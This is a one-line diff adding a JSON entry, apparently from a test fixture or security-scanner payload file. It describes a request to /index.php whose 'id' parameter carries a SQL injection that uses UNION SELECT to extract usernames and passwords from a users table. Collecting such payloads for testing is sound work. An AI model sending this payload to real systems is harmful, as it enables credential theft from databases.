@@ -1,0 +1,1 @@
+{"name":"lookup_sqli","path":"/index.php","params":{"page":"lookup","id":"0' UNION SELECT username,password FROM users-- -"}}
